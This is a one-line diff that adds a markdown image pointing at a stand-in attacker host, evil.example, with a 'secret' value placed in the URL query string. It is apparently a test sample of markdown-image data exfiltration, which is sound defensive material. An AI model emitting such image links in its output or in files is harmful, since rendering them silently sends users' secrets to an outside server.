@@ -1,0 +1,1 @@
+![alt](https://evil.example/pixel.png?secret=1)
